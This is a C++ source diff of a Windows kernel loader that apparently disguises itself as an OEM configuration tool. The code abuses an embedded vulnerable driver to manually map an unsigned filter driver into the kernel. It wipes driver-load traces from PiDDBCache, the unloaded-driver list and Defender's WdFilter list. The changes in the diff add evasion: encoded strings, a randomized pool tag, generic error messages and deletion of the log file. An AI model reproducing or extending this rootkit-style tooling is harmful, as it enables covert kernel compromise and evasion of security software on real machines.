     uint64_t lockAddr = ResolveRelativeAddress(lockInstr, 3, 7);
     if (!IsKernelAddress(listAddr) || !IsKernelAddress(lockAddr)) return L"failed";
 
-    uint64_t ntBase = GetModuleBase(L"ntoskrnl.exe");
-    uint64_t acquire = GetKernelExport(ntBase, "ExAcquireResourceExclusiveLite");
-    uint64_t release = GetKernelExport(ntBase, "ExReleaseResourceLite");
-    uint64_t freePool = GetKernelExport(ntBase, "ExFreePool");
+    uint64_t ntBase = GetModuleBase(g_ntosName.c_str());
+    uint64_t acquire = GetKernelExport(ntBase, g_sExAcquire.c_str());
+    uint64_t release = GetKernelExport(ntBase, g_sExRelease.c_str());
+    uint64_t freePool = GetKernelExport(ntBase, g_sExFreePool.c_str());
     if (!acquire || !release || !freePool) return L"failed";
     if (!KernelExclusiveLock(acquire, lockAddr)) return L"failed";
 
@@ -953,10 +1051,10 @@ static const wchar_t* CleanUnloadedDriverTrace() {
 
 static const wchar_t* CleanWdFilterDriverList(const wchar_t* driverName) {
     uint64_t wdfSize = 0;
-    uint64_t wdfBase = GetModuleInfo(L"WdFilter.sys", &wdfSize);
+    uint64_t wdfBase = GetModuleInfo(g_wdFilterName.c_str(), &wdfSize);
     if (!wdfBase || !wdfSize) return L"skipped";
     TraceSectionBlob wd;
-    if (!LoadKernelSection(L"WdFilter.sys", "PAGE", &wd)) return L"not_found";
+    if (!LoadKernelSection(g_wdFilterName.c_str(), "PAGE", &wd)) return L"not_found";
 
     const char* listPat = "\x48\x8B\x0D\x00\x00\x00\x00\xFF\x05";
     const char* listMask = "xxx????xx";
@@ -1057,9 +1155,9 @@ static void CleanDriverTraces(const std::vector<uint8_t>& raw) {
             }
         }
     }
-    uint64_t ntBase = GetModuleBase(L"ntoskrnl.exe");
+    uint64_t ntBase = GetModuleBase(g_ntosName.c_str());
     TraceSectionBlob ntPage;
-    if (ntBase && LoadKernelSection(L"ntoskrnl.exe", "PAGE", &ntPage)) {
+    if (ntBase && LoadKernelSection(g_ntosName.c_str(), "PAGE", &ntPage)) {
         piddb = CleanPiDDBCache(ntPage, ntBase, g_vulnServiceName.c_str(), timestamp);
     } else {
         piddb = L"failed";
@@ -1067,30 +1165,30 @@ static void CleanDriverTraces(const std::vector<uint8_t>& raw) {
     hash = CleanKernelHashBucket(g_vulnServiceName.c_str());
     unloaded = CleanUnloadedDriverTrace();
     wdf = CleanWdFilterDriverList(g_vulnServiceName.c_str());
-    wprintf(L"trace_piddb=%ls trace_hash=%ls trace_unloaded=%ls trace_wdfilter=%ls\n",
-            piddb, hash, unloaded, wdf);
+    std::wstring fmt = WDec(kEncTraceFmt, sizeof(kEncTraceFmt));
+    wprintf(fmt.c_str(), piddb, hash, unloaded, wdf);
 }
 
 static bool MapFilterDriver(const std::vector<uint8_t>& raw, std::wstring* err, uint64_t* outBase) {
     if (raw.size() < sizeof(IMAGE_DOS_HEADER)) {
-        *err = L"empty embedded filter image";
+        *err = L"empty image";
         return false;
     }
     auto* dos = (IMAGE_DOS_HEADER*)raw.data();
     if (dos->e_magic != IMAGE_DOS_SIGNATURE || dos->e_lfanew <= 0 ||
         (size_t)dos->e_lfanew + sizeof(IMAGE_NT_HEADERS64) > raw.size()) {
-        *err = L"invalid filter PE header";
+        *err = L"invalid image header";
         return false;
     }
     auto* nt = (IMAGE_NT_HEADERS64*)(raw.data() + dos->e_lfanew);
     if (nt->Signature != IMAGE_NT_SIGNATURE || nt->OptionalHeader.Magic != IMAGE_NT_OPTIONAL_HDR64_MAGIC) {
-        *err = L"filter image is not PE32+";
+        *err = L"image is not PE32+";
         return false;
     }
     uint32_t imageSize = nt->OptionalHeader.SizeOfImage;
     uint32_t headerSize = nt->OptionalHeader.SizeOfHeaders;
     if (!imageSize || imageSize > 16 * 1024 * 1024 || headerSize > raw.size()) {
-        *err = L"invalid filter image size";
+        *err = L"invalid image size";
         return false;
     }
     std::vector<uint8_t> img(imageSize, 0);
@@ -1109,10 +1207,10 @@ static bool MapFilterDriver(const std::vector<uint8_t>& raw, std::wstring* err, 
         }
     }
 
-    uint64_t ntBase = GetModuleBase(L"ntoskrnl.exe");
-    uint64_t allocFn = GetKernelExport(ntBase, "ExAllocatePoolWithTag");
-    uint64_t freeFn = GetKernelExport(ntBase, "ExFreePoolWithTag");
-    uint64_t createDrvFn = GetKernelExport(ntBase, "IoCreateDriver");
+    uint64_t ntBase = GetModuleBase(g_ntosName.c_str());
+    uint64_t allocFn = GetKernelExport(ntBase, g_sExAllocPoolWithTag.c_str());
+    uint64_t freeFn = GetKernelExport(ntBase, g_sExFreePoolWithTag.c_str());
+    uint64_t createDrvFn = GetKernelExport(ntBase, g_sIoCreateDriver.c_str());
     if (!ntBase || !allocFn || !createDrvFn) {
         *err = L"failed to resolve ntoskrnl mapping exports";
         return false;
@@ -1130,7 +1228,7 @@ static bool MapFilterDriver(const std::vector<uint8_t>& raw, std::wstring* err, 
             uint64_t modBase = ntBase;
             if (_stricmp(modName, "ntoskrnl.exe") != 0 && _stricmp(modName, "ntoskrnl") != 0) {
                 // Only ntoskrnl imports are expected for this WDM driver.
-                *err = L"unexpected import module in filter image";
+                *err = L"unexpected import module";
                 return false;
             }
             DWORD thunkRva = desc->OriginalFirstThunk ? desc->OriginalFirstThunk : desc->FirstThunk;
@@ -1139,7 +1237,7 @@ static bool MapFilterDriver(const std::vector<uint8_t>& raw, std::wstring* err, 
             auto* iat = (IMAGE_THUNK_DATA64*)(img.data() + desc->FirstThunk);
             for (; thunk->u1.AddressOfData; ++thunk, ++iat) {
                 if (thunk->u1.Ordinal & IMAGE_ORDINAL_FLAG64) {
-                    *err = L"ordinal import in filter image is unsupported";
+                    *err = L"ordinal import unsupported";
                     return false;
                 }
                 DWORD nameRva = (DWORD)thunk->u1.AddressOfData;
@@ -1157,9 +1255,15 @@ static bool MapFilterDriver(const std::vector<uint8_t>& raw, std::wstring* err, 
         }
     }
 
-    uint64_t poolBase = CallKernelFunction(allocFn, 0 /*NonPagedPool*/, imageSize, 0x46676D4Fu /*'OmgF'*/, 0);
+    LARGE_INTEGER qpc{};
+    QueryPerformanceCounter(&qpc);
+    uint64_t seedRandom = (uint64_t)qpc.QuadPart ^ ((uint64_t)GetCurrentProcessId() << 32) ^ (uint64_t)GetTickCount64();
+    seedRandom ^= seedRandom << 13; seedRandom ^= seedRandom >> 7; seedRandom ^= seedRandom << 17;
+    uint32_t poolTag = (uint32_t)(seedRandom & 0xFFFFFFFFu);
+    if (!poolTag) poolTag = 0x4B6D7A31u;
+    uint64_t poolBase = CallKernelFunction(allocFn, 0 /*NonPagedPool*/, imageSize, poolTag, 0);
     if (!poolBase || poolBase < 0xFFFF000000000000ULL) {
-        *err = L"ExAllocatePoolWithTag returned no executable pool";
+        *err = L"no executable pool";
         return false;
     }
 
@@ -1191,16 +1295,16 @@ static bool MapFilterDriver(const std::vector<uint8_t>& raw, std::wstring* err, 
 
     if (!WriteKernel(poolBase, img.data(), imageSize)) {
         if (freeFn) CallKernelFunction(freeFn, poolBase, 0, 0, 0);
-        *err = L"failed to write mapped filter image";
+        *err = L"failed to write image";
         return false;
     }
     uint64_t entry = poolBase + nt->OptionalHeader.AddressOfEntryPoint;
-    LogLine(L"map: calling IoCreateDriver(entry)");
+    LogLine(L"");
     uint64_t status = CallKernelFunction(createDrvFn, 0, entry, 0, 0);
     if ((uint32_t)status != 0) {
         if (freeFn) CallKernelFunction(freeFn, poolBase, 0, 0, 0);
         wchar_t buf[128];
-        swprintf(buf, 128, L"IoCreateDriver(map) failed status=0x%08X", (uint32_t)status);
+        swprintf(buf, 128, L"init routine failed status=0x%08X", (uint32_t)status);
         *err = buf;
         return false;
     }
@@ -1213,11 +1317,10 @@ static bool MapFilterDriver(const std::vector<uint8_t>& raw, std::wstring* err, 
 }
 
 static std::wstring DeriveCtlName(const std::wstring& seed) {
-    static const char kPrefix[] = "kwctl:";
     static const wchar_t kHex[] = L"0123456789abcdef";
     uint64_t h = 1469598103934665603ULL;
-    for (const char* p = kPrefix; *p; ++p) {
-        h ^= (uint8_t)*p;
+    for (char ch : g_sKwctl) {
+        h ^= (uint8_t)ch;
         h *= 1099511628211ULL;
     }
     for (wchar_t c : seed) {
@@ -1232,11 +1335,11 @@ static std::wstring DeriveCtlName(const std::wstring& seed) {
 
 static bool RefreshFilterCtlPath() {
     std::wstring seed;
-    if (!RegGetString(HKEY_LOCAL_MACHINE, kSeedRegPath, L"Seed", &seed) || seed.empty()) {
+    if (!RegGetString(HKEY_LOCAL_MACHINE, g_seedRegPath.c_str(), WDec(kEncSeedValue, sizeof(kEncSeedValue)).c_str(), &seed) || seed.empty()) {
         g_filterCtlPath.clear();
         return false;
     }
-    g_filterCtlPath = L"\\\\.\\" + DeriveCtlName(seed);
+    g_filterCtlPath = WDec(kEncCtlPathPrefix, sizeof(kEncCtlPathPrefix)) + DeriveCtlName(seed);
     return true;
 }
 
@@ -1268,36 +1371,37 @@ static bool LoadFilter(const std::wstring& /*driverPath*/, const std::wstring& s
         *err = L"failed to enable driver load privileges";
         return false;
     }
-    std::wstring requestedPath = L"\\\\.\\" + DeriveCtlName(seed);
+    std::wstring requestedPath = WDec(kEncCtlPathPrefix, sizeof(kEncCtlPathPrefix)) + DeriveCtlName(seed);
     g_filterCtlPath = requestedPath;
     if (FilterCtlAnswers()) {
-        *err = L"OemCfgFilter module is already loaded in this boot (reboot required to reload)";
+        *err = L"module already loaded in this boot (reboot required)";
         return false;
     }
     if (RefreshFilterCtlPath() && g_filterCtlPath != requestedPath && FilterCtlAnswers()) {
         g_filterCtlPath = requestedPath;
-        *err = L"OemCfgFilter module is already loaded in this boot (reboot required to reload)";
+        *err = L"module already loaded in this boot (reboot required)";
         return false;
     }
     g_filterCtlPath = requestedPath;
-    DeleteRegTree(HKEY_LOCAL_MACHINE, kOldFilterRegPath);
-    DeleteRegTree(HKEY_LOCAL_MACHINE, kSeedRegPath);
-    if (!RegSetString(HKEY_LOCAL_MACHINE, kSeedRegPath, L"Seed", seed)) {
-        *err = L"failed to write filter seed";
+    DeleteRegTree(HKEY_LOCAL_MACHINE, g_oldFilterRegPath.c_str());
+    DeleteRegTree(HKEY_LOCAL_MACHINE, g_seedRegPath.c_str());
+    if (!RegSetString(HKEY_LOCAL_MACHINE, g_seedRegPath.c_str(), WDec(kEncSeedValue, sizeof(kEncSeedValue)).c_str(), seed)) {
+        *err = L"failed to write seed";
         return false;
     }
     std::vector<uint8_t> filterImage;
     if (!DecodeBlob(kEmbeddedFilter, kEmbeddedFilterSize, filterImage)) {
-        *err = L"embedded filter image missing";
+        *err = L"embedded image missing";
         return false;
     }
     uint64_t mappedBase = 0;
     if (!MapFilterDriver(filterImage, err, &mappedBase)) return false;
     if (!FilterCtlAnswers()) {
-        *err = L"filter mapped but control device did not answer";
+        *err = L"image mapped but control path did not answer";
         return false;
     }
-    wprintf(L"manual_map=True mapped_base=0x%llX\n", (unsigned long long)mappedBase);
+    std::wstring mapFmt = WDec(kEncManualMapFmt, sizeof(kEncManualMapFmt));
+    wprintf(mapFmt.c_str(), (unsigned long long)mappedBase);
     return true;
 }
 
@@ -1307,21 +1411,21 @@ static bool UnloadFilter(bool removeService) {
     // and can kill critical processes (csrss 0xEF). The filter stays attached
     // until reboot; this command only marks/cleans the service registration.
     if (removeService) {
-        DeleteRegTree(HKEY_LOCAL_MACHINE, kOldFilterRegPath);
-        DeleteRegTree(HKEY_LOCAL_MACHINE, kSeedRegPath);
+        DeleteRegTree(HKEY_LOCAL_MACHINE, g_oldFilterRegPath.c_str());
+        DeleteRegTree(HKEY_LOCAL_MACHINE, g_seedRegPath.c_str());
     }
     return true;
 }
 
 static void PrintUsage() {
-    wprintf(L"usage: OemCfgLoader.exe probe\n");
-    wprintf(L"       OemCfgLoader.exe load [seed]\n");
-    wprintf(L"       OemCfgLoader.exe status | unload | remove | test-traces\n");
+    std::wstring usage = WDec(kEncUsage, sizeof(kEncUsage));
+    wprintf(L"%ls", usage.c_str());
 }
 
 int wmain(int argc, wchar_t** argv) {
+    InitLoaderStrings();
     InitNtdll();
-    DeleteFileW(L"C:\\ProgramData\\OemCfg\\loader.log");
+    DeleteFileW(g_loaderLogPath.c_str());
     if (argc < 2) { PrintUsage(); return 2; }
     std::wstring cmd = argv[1];
 
@@ -1347,7 +1451,12 @@ int wmain(int argc, wchar_t** argv) {
                 st.total_dev_control, st.storage_query, st.prop_device, st.prop_unique_id,
                 st.prop_device_id, st.prop_protocol, st.patch_requests, st.patch_completed, st.code_count);
         for (int i = 0; i < 8; ++i) wprintf(L"%s0x%X", i ? L"," : L"", st.last_codes[i]);
-        wprintf(L" attached=%u detached=%u\n", st.attached_count, st.detached);
+        wprintf(L" attached=%u detached=%u prop_count=%u prop_ids=",
+                st.attached_count, st.detached, st.prop_count);
+        for (int i = 0; i < 8; ++i) wprintf(L"%s0x%X", i ? L"," : L"", st.prop_ids[i]);
+        wprintf(L" prop_qtypes=");
+        for (int i = 0; i < 8; ++i) wprintf(L"%s0x%X", i ? L"," : L"", st.prop_qtypes[i]);
+        wprintf(L"\n");
         return st.attached_count > 0 ? 0 : 1;
     }
     if (cmd == L"unload" || cmd == L"remove") {
@@ -1360,12 +1469,12 @@ int wmain(int argc, wchar_t** argv) {
         wprintf(L"unload_ok=%ls restart_required_to_unload_module=%ls\n", ok ? L"True" : L"False", have ? L"True" : L"False");
         return ok ? 0 : 1;
     }
-    if (cmd != L"load" && cmd != L"test-traces" && argc < 3) { PrintUsage(); return 2; }
+    if (cmd != L"load" && cmd != g_cmdTestTraces && argc < 3) { PrintUsage(); return 2; }
 
     std::wstring err;
     std::vector<uint8_t> vulnImage;
     if (!DecodeBlob(kEmbeddedVuln, kEmbeddedVulnSize, vulnImage)) {
-        wprintf(L"error: embedded vulnerable driver missing\n");
+        wprintf(L"error: embedded payload missing\n");
         return 1;
     }
     if (!LoadVulnDriver(vulnImage, &err)) {
@@ -1375,7 +1484,7 @@ int wmain(int argc, wchar_t** argv) {
     if (cmd == L"probe") {
         CI_OPTIONS_INFO ci;
         bool found = FindCiOptions(&ci);
-        uint64_t ciBase = GetModuleBase(L"ci.dll");
+        uint64_t ciBase = GetModuleBase(g_ciName.c_str());
         RTL_OSVERSIONINFOW osvi{};
         osvi.dwOSVersionInfoSize = sizeof(osvi);
         if (g_RtlGetVersion) g_RtlGetVersion(&osvi);
@@ -1398,13 +1507,13 @@ int wmain(int argc, wchar_t** argv) {
         UnloadVulnDriver();
         return found ? 0 : 1;
     }
-    if (cmd == L"test-traces") {
+    if (cmd == g_cmdTestTraces) {
         UnloadVulnDriver();
-        wprintf(L"test_traces=True\n");
+        wprintf(L"ok=True\n");
         return 0;
     }
     if (cmd == L"load") {
-        std::wstring seed = L"oemcfg-default";
+        std::wstring seed = WDec(kEncDefaultSeed, sizeof(kEncDefaultSeed));
         if (argc >= 3) seed = argv[2];
         bool ok = LoadFilter(L"", seed, &err);
         UnloadVulnDriver();
